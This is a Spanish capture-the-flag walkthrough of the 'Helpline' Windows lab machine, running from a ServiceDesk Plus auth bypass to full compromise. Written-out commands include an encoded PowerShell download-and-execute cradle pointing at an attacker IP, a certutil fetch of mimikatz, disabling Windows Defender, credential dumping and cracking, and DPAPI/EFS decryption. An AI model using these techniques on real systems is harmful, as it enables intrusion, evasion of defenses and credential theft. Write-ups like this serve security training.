@@ -1,0 +1,86 @@
+Helpline - Hard (W)
+
+Los puertos abiertos son: 135 (SMRPC),445 (SMB),5985 (WinRM),8080 (HTTP),49667. Al abrir el servidor web nos encontramos un login corriendo ServiceDesk Plus. Podemos iniciar
+sesión si utilizamos las credenciales por defecto: Usuario: "guest" Contraseña: "guest". Buscamos en searchsploit vulnerablidades posible para ServiceDesk Plus y encontramos
+una forma de enumerar usuarios sin necesidad de iniciar sesión. Consiste en añadir "/servlet/AJaxServlet?action=checkUser&search=guest" en la URL para que el servidor 
+compruebe si el usuario indicado existe. Con esto encontramos que un usuario válido es : "administrator".
+Otra vulverablidad que nos aparece es el Authentication Bypass: si accedemos a http://[IP]:8080/mc llegaremos a una sección específica para móviles en la que podremos
+inicar sesión; debemos poner en ambos campos (usuario y contraseña) el nombre del usuario del que queramos hacer login, siendo en este caso administrator, y una vez logeados,
+quitamos el /mc/ de la URL y tendremos acceso completo a la aplicación con el usuario administrator.
+Hay una forma de conseguir RCE en ServiceDesk Plus siendo administrador. Tenemos que ir a la sección: 
+Admin -> Personalización del servicio de asistencia -> activadores personalizados. Ahí podremos crear una tarea la cual puede ejecutar comandos cuando se cumpla alguna condición
+al crear un ticket.
+
+En el campo para introducir el comando introducimos: 
+cmd /c powershell -nop -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4AZABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAIgBoAHQAdABwADoALwAvADEAMAAuAD
+EAMAAuADEANAAuADEAMgA2AC8AcAAuAHAAcwAxACIAKQAKAA==
+
+cmd /c powershell le dice al sistema que quermos ejecutar el comando a continuación.
+-nop -enc sirver para especificar que el comando está en base 64 y que deberá ser decodificado.
+El comando decodificado es: IEX(New-Object Net.WebClient).downloadString("http://10.10.14.126/p.ps1") este comando descarga el archvo indicado (p.ps1) de un servidor http
+alojado en la ip especificada. El servidor podemos levantarlo con python3 (sudo python3 -m http.server 80).
+
+Creamos un ticket para que se ejecute el comando y ganamos acceso a la máquina con el usuario: "nt authority system". Encontramos la flag de user en el escritorio del usuario 
+"tolu", pero al intentar abrirlo no tenemos los permisos suficientes. Utilizamos (pcipher /c user.txt) para comprobar si el archivo está cifrado y nos responde que el único
+usuario que puede descifrarlo es "tolu". 
+Si probamos a abrir la flag de root tampoco podemos, y encontramos que solo puede ser descifrada por el usuario "Administrator"
+
+Intentamos utilizar mimikatz en C:\ProgramData, pasándolo desde nuestra máquina principal a la víctima con un servidor http y con el comando:
+(certutil.exe -f -urlcache -split http://10.10.14.126/mimikatz.exe mimikatz.exe) pero al intentar ejecutarlo, nos salta el antivirus de windows.
+Al ser el usuario administrador, podemos desactivar Windows Defender con el comando (Set-MpPreference -DisableRealtimeMonitoring $true).
+
+Al ejecutar mimikatz encontramos varios Hashes de varios usuarios y utilizando la web "crackstation" podemos descrifrar el hash perteneciente al usuario "zachary", cuya 
+contraseña es: "0987654321". 
+
+Por otra parte el usuario actual puede leer logs del sistema, es decir, puede leer todos los comandos que se han ejecutado. Esto puede servir para intentar ver información
+sensible que se haya introducido por consola. Para leer los logs utilizamos Get-WinEvent:
+(Get-WinEvent -FilterHashtable @{Logname='security';id=4688} | Get-WinEventData | Select e_CommandLine | ft -AutoSize). El id "4688" indica que queremos ver únicamente los logs
+de comandos por consola. En estos logs podemos ver la contraseña del usuario tolu: "!zaq1234567890pl!99". Sabemos que el usuario tolu tiene permisos para conectarse mediante
+WinRM, por lo que utilizamos evil-WinRM para acceder como el usuario. Incluso accediendo como el usuario tolu, aun no puedo abrir el archivo.
+Es posible descifrarlo con mimikatz si tenemos la contraseña del usuario al cual pertenece el archivo cifrado. Consta de varios pasos:
+
+  - Obtener el certificado: .\mimikatz.exe "crypto::system /file:C:\Users\tolu\AppData\Roaming\Microsoft\SystemCertificates\My\Certificates\91EF5D08D1F7C60AA0E4CEE73E050639A6692F
+  29 /export" "exit" --> Nos dará un archvo .der el cual tenemos que pasar a nuestra máquina local.
+
+  - Desencriptar la masterkey: .\mimikatz.exe "dpapi::masterkey /in:C:\Users\tolu\AppData\Roaming\Microsoft\Protect\S-1-5-21-3107372852-1132949149-763516304-1011\2f452fc5-c6d2-4
+  706-a4f7-1cd6b891c017 /password:!zaq1234567890pl!99" "exit" --> Nos da un sha1: "8ece5985210c26ecf3dd9c53a38fc58478100ccb"
+
+  - Desencriptar la clave privada: .\mimikatz.exe "dpapi::capi /in:C:\Users\tolu\AppData\Roaming\Microsoft\Crypto\RSA\S-1-5-21-3107372852-1132949149-763516304-1011\307da0c2172e73
+  b4af3e45a97ef0755b_86f90bf3-9d4c-47b0-bc79-380521b14c85 /masterkey:8ece5985210c26ecf3dd9c53a38fc58478100ccb" "exit" --> Nos da un archivo .pvk
+
+  En la máquina local:
+  -Crear la clave pública: openssl x509 -inform DER -ouform PEM -in 91EF5D08D1F7C60AA0E4CEE73E050639A6692F29.der -out public.pem 
+  
+  -Crear la clave privada: openssl rsa -inform PVK -outform PEM -in dpapi_exchange_capi_0_e65e6804-f9cd-4a35-b3c9-c3a72a162e4d.keyx.rsa.pvk -out private.pem
+
+  -Crear archivo .pfx: openssl pkcs12 -in public.pem -inkey private.pem -password pass:mimikatz -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx
+
+  Este archivo cert.pfx tenemos que pasarlo a la máquina víctima y hacer: (certutil -user -p mimikatz -importpfx cert.pfx NoChain,NoRoot). Una vez hecho seto, tenemos acceso 
+  a la flag de usuario.
+
+Para escalar privilegios primero nos fijamos en que en el escritorio del usuario leo hay un archivo llamado "admin-pass.xml" el cual está cifrado para leo.
+Haciendo (tasktlist -v ) para ver los procesos vemos que leo tiene una consola abierta. Para acceder a ella, vamos a instalar tightVNC en la máquina víctima.
+Una vez instalado nos conectamos desde la máquina local (vncviewer 10.129.96.159) y al abrir admin-pass.xml encontramos un secure string. Para pasar esa cadena a texto claro
+hacemos primero ($ss = ConvertTo-SecureString "[cadena]") y después ($cred = New-Object System.Management.Automation.PSCredential('administrator', $ss)).
+Al mostrar el contenido de $cred con ($cred.getNetworkCredetial() | fl) vemos que la contraseña de administrator es: "mb@letmein@SERVER#acc".
+
+Para conseguir ejecutar comandos como el usuario administrator utilizamos un script de python:
+
+  import winrm
+
+  session = winrm.Session(
+      '10.129.96.159',
+      auth=('administrator', 'mb@letmein@SERVER#acc'),
+      transport='credssp',
+      server_cert_validation='ignore'
+  )
+
+  r = session.run_ps('Get-Content C:\\Users\\Administrator\\Desktop\\root.txt')
+  print(r.std_out.decode())
+  print(r.std_err.decode())
+
+
+Básicamente utiliza la librería winrm para que python se pueda conectar mediante WinRM, y dándole las credenciales que hemos encontrado podemos ejecutar los comandos que le 
+indiquemos abajo.
+
+Con esto podemos leer el contenido de root.txt
